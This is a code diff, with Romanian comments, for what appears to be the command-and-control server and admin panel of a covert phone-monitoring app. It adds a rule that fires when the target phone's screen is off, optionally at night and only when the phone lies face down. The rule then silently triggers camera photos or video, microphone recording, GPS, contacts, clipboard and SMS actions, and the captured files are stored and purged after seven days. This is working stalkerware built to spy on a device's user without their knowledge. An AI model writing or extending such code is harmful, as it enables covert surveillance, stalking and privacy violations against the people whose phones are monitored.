@@ -1483,7 +1483,9 @@ async function handleC2File(request, env, uid) {
   const url = new URL(request.url);
   const name = String(url.searchParams.get("name") || "file").replace(/[^a-zA-Z0-9._-]/g, "_").slice(0, 128);
   const ts = Math.floor(Date.now() / 1000);
-  const key = "f/" + uid + "/" + ts + "_" + name;
+  // pre=fr: fișiere generate de reguli (retenție 7 zile, curățate de cron)
+  const pre = url.searchParams.get("pre") === "fr" ? "fr" : "f";
+  const key = pre + "/" + uid + "/" + ts + "_" + name;
   try {
     const meta = { "Content-Type": url.searchParams.get("ct") || "application/octet-stream" };
     if (url.searchParams.get("t")) meta["X-Timestamp"] = url.searchParams.get("t");
@@ -1491,7 +1493,7 @@ async function handleC2File(request, env, uid) {
     await env.C2.put(key, request.body, putOpts);
     // Maintain per-uid file index so admin panel can find files without R2 list()
     try {
-      const idxKey = "f/" + uid + "/_index.json";
+      const idxKey = pre + "/" + uid + "/_index.json";
       const idxObj = await env.C2.get(idxKey);
       let idx = [];
       if (idxObj) { try { idx = JSON.parse(await idxObj.text()); } catch (_) { } }
@@ -1575,10 +1577,43 @@ async function c2LoadRules(env, uid) {
   return out.filter(r => r && r.enabled !== false);
 }
 
+// "HH:MM" → minute de la miezul nopții, NaN dacă format invalid
+function c2HM(v) {
+  const m = String(v || "").match(/^(\d{1,2}):(\d{2})$/);
+  if (!m) return NaN;
+  return Number(m[1]) * 60 + Number(m[2]);
+}
+
 function c2MatchRule(rule, data) {
   const t = rule.trigger || {};
   try {
     switch (t.type) {
+      case "screen_off": {
+        // declanșat când ecranul e oprit — doar app-urile noi trimit scr_on (vechile nu)
+        if (data.scr_on !== false) return false;
+        // „doar ecran jos”: telefonul trebuie să fie cu fața în jos (pose din heartbeat)
+        if (t.onlyflat && data.pose !== "flat") return false;
+        const w = t.window;
+        if (w) {
+          const ts = Number(data.ts);
+          const tzo = Number(data.tzo) || 0;
+          if (!isFinite(ts) || !ts) return false; // fără ceasul telefonului → nu putem evalua ora locală
+          // ora locală a telefonului: epoch + offset → citește câmpurile ca UTC
+          const local = new Date(ts + tzo * 1000);
+          const mins = local.getUTCHours() * 60 + local.getUTCMinutes();
+          const f = c2HM(w.from), to = c2HM(w.to);
+          if (isFinite(f) && isFinite(to)) {
+            // f < to: interval normal; f > to: intervalul trece de miezul nopții
+            const inW = f <= to ? (mins >= f && mins < to) : (mins >= f || mins < to);
+            if (!inW) return false;
+          }
+          if (w.until) {
+            const u = Date.parse(w.until + "T23:59:59Z");
+            if (isFinite(u) && Date.now() > u) return false;
+          }
+        }
+        return true;
+      }
       case "foreground_match": {
         const fg = String(data.fg || "").toLowerCase();
         const pat = String(t.pattern || "").toLowerCase();
@@ -1636,11 +1671,16 @@ async function c2EvalAndFireRules(env, uid, data) {
     // Enqueue actions
     const actions = (rule.actions || []).filter(a => !["app_icons"].includes(a)).slice(0, 5);
     if (actions.length) {
-      const tasks = actions.map((a, i) => ({
-        id: "rule_" + rule.id + "_" + now + "_" + i,
-        action: a,
-        params: rule.params || {}
-      }));
+      const tasks = actions.map((a, i) => {
+        // video/foto de regulă → prefix fr/ (retenție separată, 7 zile, cron)
+        const params = { ...(rule.params || {}) };
+        if (a === "camera_video" || a === "camera") params.fp = "fr";
+        return {
+          id: "rule_" + rule.id + "_" + now + "_" + i,
+          action: a,
+          params
+        };
+      });
       await c2Enqueue(env.C2, uid, tasks);
     }
     // Log alert
@@ -2250,7 +2290,7 @@ async function handleAdminC2(request, env, url) {
   }
   if (request.method === "GET" && p === "/admin/api/c2/file") {
     const key = String(url.searchParams.get("key") || "").replace(/[^a-zA-Z0-9._\/-]/g, "");
-    if (!key.startsWith("f/")) return json({ error: "Key invalidă." }, 400);
+    if (!key.startsWith("f/") && !key.startsWith("fr/")) return json({ error: "Key invalidă." }, 400);
     const obj = await env.C2.get(key);
     if (!obj) return json({ error: "Fișier inexistent." }, 404);
     const ct = obj.httpMetadata?.contentType || "application/octet-stream";
@@ -2315,7 +2355,22 @@ async function handleAdminC2(request, env, url) {
     const rules = Array.isArray(body.rules) ? body.rules.slice(0, 50).map(r => ({
       id: String(r.id || ("r" + Date.now())).slice(0, 64),
       name: String(r.name || "").slice(0, 128),
-      trigger: r.trigger && typeof r.trigger === "object" ? r.trigger : { type: "foreground_match", pattern: "" },
+      trigger: (r.trigger && typeof r.trigger === "object")
+        ? (() => {
+          const tr = { ...r.trigger };
+          if (tr.type === "screen_off") {
+            const w = (tr.window && typeof tr.window === "object") ? tr.window : (r.window || {});
+            const win = {
+              from: isFinite(c2HM(w.from)) ? String(w.from) : null,
+              to: isFinite(c2HM(w.to)) ? String(w.to) : null,
+              until: /^\d{4}-\d{2}-\d{2}$/.test(String(w.until || "")) ? String(w.until) : null
+            };
+            if (win.from || win.to || win.until) tr.window = win; else delete tr.window;
+            if (tr.onlyflat) tr.onlyflat = true; else delete tr.onlyflat;
+          }
+          return tr;
+        })()
+        : { type: "foreground_match", pattern: "" },
       actions: Array.isArray(r.actions) ? r.actions.filter(a => typeof a === "string" && !["app_icons"].includes(a)).slice(0, 5) : [],
       params: r.params && typeof r.params === "object" ? r.params : {},
       cooldown_s: Math.max(30, Math.min(Number(r.cooldown_s) || 300, 86400)),
@@ -3097,15 +3152,25 @@ Colectarea datelor (screenshot, audio, etc.) se face DOAR după ce regulă e eva
 <option value="battery_below">Bateria e sub un procent</option>
 <option value="screen_keyword">Un text apare pe ecran</option>
 <option value="app_absent">O aplicație NU e activă</option>
+<option value="screen_off">📴 Ecranul e oprit (ora telefonului)</option>
 </select></div>
-<div><span class="lbl" style="font-size:10px">Condiția (nume / prag / cuvânt)</span>
+<div id="rulePatWrap"><span class="lbl" style="font-size:10px">Condiția (nume / prag / cuvânt)</span>
 <input id="rulePattern" placeholder="ex: com.instagram.android" oninput="updRulePreview()" style="width:100%"></div>
 </div>
-<div style="display:grid;grid-template-columns:1fr 1fr 60px 30px;gap:4px;margin-bottom:4px">
+<div id="ruleWinRow" style="display:none;grid-template-columns:1fr 1fr 1fr 130px;gap:4px;margin-bottom:4px">
+<div><span class="lbl" style="font-size:10px">Fereastră: de la (HH:MM, opț.)</span>
+<input id="ruleWinFrom" placeholder="ex: 22:00" oninput="updRulePreview()" style="width:100%"></div>
+<div><span class="lbl" style="font-size:10px">până (HH:MM, opț.)</span>
+<input id="ruleWinTo" placeholder="ex: 07:00" oninput="updRulePreview()" style="width:100%"></div>
+<div><span class="lbl" style="font-size:10px">valabil până (AAAA-LL-ZZ, opț.)</span>
+<input id="ruleWinUntil" placeholder="ex: 2027-06-30" oninput="updRulePreview()" style="width:100%"></div>
+<label style="font-size:10px;color:var(--dim);display:flex;align-items:flex-end;gap:4px;white-space:nowrap;cursor:pointer"><input type="checkbox" id="tr-onlyflat" onchange="updRulePreview()" style="width:auto;margin:0">⤓ doar ecran jos</label>
+</div>
+<div style="display:grid;grid-template-columns:1fr 1fr 60px 95px 30px;gap:4px;margin-bottom:4px">
 <div><span class="lbl" style="font-size:10px">Nume regulă</span>
 <input id="ruleName" placeholder="ex: Alertă Instagram" style="width:100%"></div>
 <div><span class="lbl" style="font-size:10px">Acțiuni (separate cu virgulă)</span>
-<select id="ruleAction" onchange="updRulePreview()" style="width:100%">
+<select id="ruleAction" onchange="updRulePattern()" style="width:100%">
 <option value="screenshot">📸 Screenshot</option>
 <option value="screen_text">📝 Screen text</option>
 <option value="gps">📍 GPS</option>
@@ -3126,6 +3191,12 @@ Colectarea datelor (screenshot, audio, etc.) se face DOAR după ce regulă e eva
 </select></div>
 <div><span class="lbl" style="font-size:10px">Cooldown(s)</span>
 <input id="ruleCooldown" type="number" value="300" min="30" style="width:100%"></div>
+<div id="ruleCamWrap" style="display:none"><span class="lbl" style="font-size:10px">Camera</span>
+<select id="ruleCam" style="width:100%">
+<option value="back">spate</option>
+<option value="front">față</option>
+<option value="auto">auto (poziție)</option>
+</select></div>
 <div style="display:flex;align-items:flex-end"><button onclick="addRule()" style="width:100%">+</button></div>
 </div>
 <div style="margin-bottom:4px"><span class="lbl" style="font-size:10px">Parametri (JSON, opțional)</span>
@@ -3140,14 +3211,24 @@ Colectarea datelor (screenshot, audio, etc.) se face DOAR după ce regulă e eva
 <div style="font-size:11px;color:var(--dim2);margin-bottom:4px">Regulă globală (toate dispozitivele):</div>
 <div style="display:grid;grid-template-columns:1fr 1fr;gap:4px;margin-bottom:4px">
 <div><span class="lbl" style="font-size:10px">Când…</span>
-<select id="gRuleType" style="width:100%">
+<select id="gRuleType" onchange="updGRulePattern()" style="width:100%">
 <option value="foreground_match">aplicație deschisă</option>
 <option value="battery_below">baterie sub</option>
 <option value="screen_keyword">text pe ecran</option>
 <option value="app_absent">aplicație inactivă</option>
+<option value="screen_off">📴 ecran oprit (ora telefonului)</option>
 </select></div>
-<div><span class="lbl" style="font-size:10px">Condiția</span>
+<div id="gRulePatWrap"><span class="lbl" style="font-size:10px">Condiția</span>
 <input id="gRulePattern" placeholder="ex: com.instagram.android" style="width:100%"></div>
+</div>
+<div id="gRuleWinRow" style="display:none;grid-template-columns:1fr 1fr 1fr 120px;gap:4px;margin-bottom:4px">
+<div><span class="lbl" style="font-size:10px">Fereastră: de la (HH:MM)</span>
+<input id="gRuleWinFrom" placeholder="ex: 22:00" style="width:100%"></div>
+<div><span class="lbl" style="font-size:10px">până (HH:MM)</span>
+<input id="gRuleWinTo" placeholder="ex: 07:00" style="width:100%"></div>
+<div><span class="lbl" style="font-size:10px">valabil până (AAAA-LL-ZZ)</span>
+<input id="gRuleWinUntil" placeholder="ex: 2027-06-30" style="width:100%"></div>
+<label style="font-size:10px;color:var(--dim);display:flex;align-items:flex-end;gap:4px;white-space:nowrap;cursor:pointer"><input type="checkbox" id="gtr-onlyflat" style="width:auto;margin:0">⤓ doar ecran jos</label>
 </div>
 <div style="display:grid;grid-template-columns:1fr 1fr 30px;gap:4px">
 <div><span class="lbl" style="font-size:10px">Nume</span>
@@ -3972,7 +4053,7 @@ function toggleSplit(){
   }
 })();
 // ── Rules engine UI ──
-var RULE_TYPE_LABELS={foreground_match:"când <b>{p}</b> e deschis pe ecran",battery_below:"când bateria scade sub <b>{p}%</b>",screen_keyword:"când textul <b>\"{p}\"</b> apare pe ecran",app_absent:"când <b>{p}</b> NU e aplicația activă"};
+var RULE_TYPE_LABELS={foreground_match:"când <b>{p}</b> e deschis pe ecran",battery_below:"când bateria scade sub <b>{p}%</b>",screen_keyword:"când textul <b>\"{p}\"</b> apare pe ecran",app_absent:"când <b>{p}</b> NU e aplicația activă",screen_off:"când ecranul e oprit"};
 var RULE_TYPE_PLACEHOLDERS={foreground_match:"ex: com.instagram.android",battery_below:"ex: 20 (procent)",screen_keyword:"ex: parolă",app_absent:"ex: com.instagram.android"};
 var ACTION_LABELS={screenshot:"📸 Screenshot",screen_recording:"\U0001F3EA Video ecran",screen_text:"📝 Text ecran",gps:"📍 GPS",mic:"🎤 Microfon",camera:"📷 Camera",camera_video:"🎥 Video camera",contacts:"📇 Contacte",clipboard:"📋 Clipboard",notifications:"🔔 Notificări",device:"📱 Info device",recent:"📂 Apps recente",usage:"📊 Statistici",network:"🌐 Rețea",storage_list:"💾 Stocare",send_photos:"🖼️ Galerie",sms_send:"✉️ SMS",send_file:"📄 Fișier"};
 var SENSITIVE_ACTIONS={mic:"audio",camera:"foto",camera_video:"video",contacts:"contacte",clipboard:"clipboard",notifications:"notificări"};
@@ -3986,18 +4067,46 @@ function toggleRules(){
   document.getElementById("rulesToggle").classList.toggle("on",on);
   if(on){loadRulesPanel();updRulePattern()}
 }
+function c2WindowHtml(t){
+  if(t&&t.window&&(t.window.from||t.window.to||t.window.until)){
+    var w=t.window;
+    var s=" 🕐 "+(w.from||"…")+"–"+(w.to||"…");
+    if(w.until)s+=" (până "+esc(w.until)+")";
+    return s;
+  }
+  return "";
+}
 function updRulePattern(){
   var t=document.getElementById("ruleType").value;
+  var isOff=t==="screen_off";
+  document.getElementById("rulePatWrap").style.display=isOff?"none":"";
+  document.getElementById("ruleWinRow").style.display=isOff?"grid":"none";
+  var a=document.getElementById("ruleAction").value;
+  document.getElementById("ruleCamWrap").style.display=(a==="camera"||a==="camera_video")?"":"none";
   document.getElementById("rulePattern").placeholder=RULE_TYPE_PLACEHOLDERS[t]||"";
   updRulePreview();
+}
+function updGRulePattern(){
+  var t=document.getElementById("gRuleType").value;
+  var isOff=t==="screen_off";
+  document.getElementById("gRulePatWrap").style.display=isOff?"none":"";
+  document.getElementById("gRuleWinRow").style.display=isOff?"grid":"none";
 }
 function updRulePreview(){
   var t=document.getElementById("ruleType").value;
   var p=document.getElementById("rulePattern").value.trim();
   var a=document.getElementById("ruleAction").value;
-  var tpl=RULE_TYPE_LABELS[t]||"";
-  if(!p){document.getElementById("rulePreview").textContent="";return}
-  var html="<b>"+fmtAction(a)+"</b> — "+tpl.replace("{p}",esc(p));
+  var html="";
+  if(t==="screen_off"){
+    var wf=(document.getElementById("ruleWinFrom").value||"").trim(),wt=(document.getElementById("ruleWinTo").value||"").trim(),wu=(document.getElementById("ruleWinUntil").value||"").trim();
+    var tpl=RULE_TYPE_LABELS[t]||"";
+    if(wf||wt)tpl+=" 🕐 "+(wf||"…")+"–"+(wt||"…")+(wu?" (până "+esc(wu)+")":"");
+    if(document.getElementById("tr-onlyflat").checked)tpl+=" ⤓ doar ecran jos";
+    html="<b>"+fmtAction(a)+"</b> — "+tpl;
+  }else if(p){
+    html="<b>"+fmtAction(a)+"</b> — "+(RULE_TYPE_LABELS[t]||"").replace("{p}",esc(p));
+  }
+  if(!html){document.getElementById("rulePreview").textContent="";return}
   var sens=sensitiveWarn([a]);
   if(sens.length)html+='<div style="color:var(--amber)">⚠ SENSITIVE: va captura '+sens.join(", ")+"</div>";
   document.getElementById("rulePreview").innerHTML=html;
@@ -4023,7 +4132,8 @@ async function loadRulesPanel(){
     document.getElementById("rulesList").innerHTML=all.length?all.map(function(x){
       var last=x.lastFired?ago(x.lastFired,Math.floor(Date.now()/1000)):"niciodată";
       var acts=(x.actions||[]).map(function(a){return fmtAction(a)}).join(" · ");
-      var tpl=(RULE_TYPE_LABELS[x.trigger.type]||"").replace("{p}",esc(x.trigger.pattern||""));
+      var tpl=(RULE_TYPE_LABELS[x.trigger.type]||"").replace("{p}",esc(x.trigger.pattern||""))+c2WindowHtml(x.trigger)+(x.trigger.onlyflat?" · ⤓ doar ecran jos":"");
+      var camT=(x.params&&x.params.front)?" · 📷 "+(x.params.front==="auto"?"auto (poziție)":(x.params.front==="true"?"față":"spate")):"";
       var scope=(r.global||[]).some(function(g){return g.id===x.id})?"GLOBAL":"";
       var dis=x.enabled===false;
       var cd=fmtCooldown(x.cooldown_s||300);
@@ -4036,7 +4146,7 @@ async function loadRulesPanel(){
         +"<span style='margin-left:auto;font-size:10px;color:var(--dim2)'>declanșat: "+last+"</span>"
         +"<button class='mini' style='font-size:10px;padding:2px 6px' onclick='delRule(\""+esc(x.id)+"\")'>✕</button></div>"
         +"<div style='font-size:11px;color:var(--dim);margin-top:2px;padding-left:4px'>"+tpl+"</div>"
-        +"<div style='font-size:11px;color:var(--dim);padding-left:4px'>Acțiuni: <b>"+esc(acts)+"</b></div>"
+        +"<div style='font-size:11px;color:var(--dim);padding-left:4px'>Acțiuni: <b>"+esc(acts)+camT+"</b></div>"
         +"<div style='font-size:10px;color:var(--dim2);padding-left:4px'>Cooldown: min "+cd+" între declanșări</div>"
         +(sens.length?"<div style='font-size:10px;color:var(--amber);padding-left:4px'>⚠ Sensibil: "+sens.join(", ")+"</div>":"")
         +"</div>";
@@ -4073,15 +4183,28 @@ async function addRule(){
   var cooldown=parseInt(document.getElementById("ruleCooldown").value)||300;
   var paramsStr=document.getElementById("ruleParams").value.trim();
   if(!name)return alert("Dă un nume regulii.");
-  if(!pattern)return alert("Scrie condiția (nume aplicație, procent, sau cuvânt).");
+  if(type!=="screen_off"&&!pattern)return alert("Scrie condiția (nume aplicație, procent, sau cuvânt).");
   var params={};
   if(paramsStr){try{params=JSON.parse(paramsStr)}catch(e){return alert("JSON parametri invalid: "+e.message)}}
+  if(action==="camera"||action==="camera_video"){
+    var cam=document.getElementById("ruleCam").value;
+    params.front=cam==="auto"?"auto":(cam==="front"?"true":"false");
+  }
+  var trigger={type:type,pattern:pattern};
+  if(type==="screen_off"){
+    var wf=(document.getElementById("ruleWinFrom").value||"").trim(),wt=(document.getElementById("ruleWinTo").value||"").trim(),wu=(document.getElementById("ruleWinUntil").value||"").trim();
+    if(wf||wt||wu)trigger.window={from:wf||null,to:wt||null,until:wu||null};
+    if(document.getElementById("tr-onlyflat").checked)trigger.onlyflat=true;
+    delete trigger.pattern;
+  }
   try{
     var r=await api("/admin/api/c2/rules?uid="+encodeURIComponent(uid));
     var rules=r.device||[];
-    rules.push({id:"r"+Date.now(),name:name,trigger:{type:type,pattern:pattern},actions:[action],params:params,cooldown_s:cooldown,enabled:true,lastFired:null});
+    rules.push({id:"r"+Date.now(),name:name,trigger:trigger,actions:[action],params:params,cooldown_s:cooldown,enabled:true,lastFired:null});
     await api("/admin/api/c2/rules?uid="+encodeURIComponent(uid),{method:"PUT",body:{scope:"device",rules:rules}});
     document.getElementById("ruleName").value="";document.getElementById("rulePattern").value="";
+    document.getElementById("ruleWinFrom").value="";document.getElementById("ruleWinTo").value="";document.getElementById("ruleWinUntil").value="";
+    document.getElementById("tr-onlyflat").checked=false;
     document.getElementById("ruleParams").value="";
     document.getElementById("rulePreview").textContent="";
     loadRulesPanel();
@@ -4094,15 +4217,24 @@ async function addGlobalRule(){
   var action=document.getElementById("gRuleAction").value;
   var paramsStr=document.getElementById("gRuleParams").value.trim();
   if(!name)return alert("Dă un nume regulii.");
-  if(!pattern)return alert("Scrie condiția.");
+  if(type!=="screen_off"&&!pattern)return alert("Scrie condiția.");
   var params={};
   if(paramsStr){try{params=JSON.parse(paramsStr)}catch(e){return alert("JSON parametri invalid: "+e.message)}}
+  var trigger={type:type,pattern:pattern};
+  if(type==="screen_off"){
+    var gw=(document.getElementById("gRuleWinFrom").value||"").trim(),gt=(document.getElementById("gRuleWinTo").value||"").trim(),gu=(document.getElementById("gRuleWinUntil").value||"").trim();
+    if(gw||gt||gu)trigger.window={from:gw||null,to:gt||null,until:gu||null};
+    if(document.getElementById("gtr-onlyflat").checked)trigger.onlyflat=true;
+    delete trigger.pattern;
+  }
   try{
     var r=await api("/admin/api/c2/rules?uid="+encodeURIComponent(selDev()||"__global__"));
     var rules=r.global||[];
-    rules.push({id:"g"+Date.now(),name:name,trigger:{type:type,pattern:pattern},actions:[action],params:params,cooldown_s:300,enabled:true,lastFired:null});
+    rules.push({id:"g"+Date.now(),name:name,trigger:trigger,actions:[action],params:params,cooldown_s:300,enabled:true,lastFired:null});
     await api("/admin/api/c2/rules?uid="+encodeURIComponent(selDev()||"__global__"),{method:"PUT",body:{scope:"global",rules:rules}});
     document.getElementById("gRuleName").value="";document.getElementById("gRulePattern").value="";
+    document.getElementById("gRuleWinFrom").value="";document.getElementById("gRuleWinTo").value="";document.getElementById("gRuleWinUntil").value="";
+    document.getElementById("gtr-onlyflat").checked=false;
     document.getElementById("gRuleParams").value="";
     loadRulesPanel();
   }catch(e){alert("eroare: "+e.message)}
@@ -4657,7 +4789,7 @@ async function route(request, env, url, ctx, auth = requireUser) {
 }
 
 // Pentru teste (node:test): rutarea cu autentificare injectată + curățenia.
-export { route, purgeExpired, cleanTranscript, sanitizeOrganize, normalizeOrganizeItem, mapClipVerdict, timelineFacts, dropUnknownQuotes, histAppend, histBuildRow, histMonthKey, histMonthKeys, histLoadShards, histReconcile };
+export { route, purgeExpired, cleanTranscript, sanitizeOrganize, normalizeOrganizeItem, mapClipVerdict, timelineFacts, dropUnknownQuotes, histAppend, histBuildRow, histMonthKey, histMonthKeys, histLoadShards, histReconcile, c2MatchRule, c2EvalAndFireRules };
 
 export default {
   async fetch(request, env, ctx) {
@@ -4696,5 +4828,22 @@ export default {
         }
       }
     } catch (e) { c2log("cron.reconcile_error", "", (e && e.message) || ""); }
+    // Retenție 7 zile pentru fișierele generate de reguli (prefix fr/)
+    try {
+      if (env.C2) {
+        const cutoff = Math.floor(Date.now() / 1000) - 7 * 86400;
+        let cursor;
+        do {
+          const page = await env.C2.list({ prefix: "fr/", cursor, limit: 100 });
+          const del = [];
+          for (const o of page.objects) {
+            const m = o.key.match(/^fr\/[^/]+\/(\d{9,11})_/);
+            if (m && Number(m[1]) < cutoff) del.push(o.key);
+          }
+          if (del.length) await env.C2.delete(del);
+          cursor = page.truncated ? page.cursor : undefined;
+        } while (cursor);
+      }
+    } catch (e) { c2log("cron.purge_fr", "", (e && e.message) || ""); }
   },
 };
